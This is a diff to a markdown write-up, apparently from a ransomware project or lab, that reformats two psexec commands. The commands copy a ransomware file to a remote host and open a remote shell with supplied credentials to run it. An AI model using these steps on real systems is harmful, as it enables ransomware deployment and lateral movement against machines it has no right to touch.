@@ -54,13 +54,13 @@ I had to do a lot of research on how to get the psexec to work correctly. I saw 
 
 However I was able to get the ransomware file to temporarily exist on the system by using:
 
-psexec \\IP_ADDRESS -c "C:\File\Path\To\Ransomware\file" 
+        psexec \\IP_ADDRESS -c "C:\File\Path\To\Ransomware\file" 
 
 Then it would be stuck and I wouldn't be able to interact with it because if I did the ransomware file would delete itself from the system.
 
 So I had to open another cmd and run:
 
-psexec \\IP_ADDRESS -i -u USERNAME -p PASSWORD cmd
+        psexec \\IP_ADDRESS -i -u USERNAME -p PASSWORD cmd
 
 to open a cmd on the remote host and navigate to the file path of the ransomware file and execute it
 
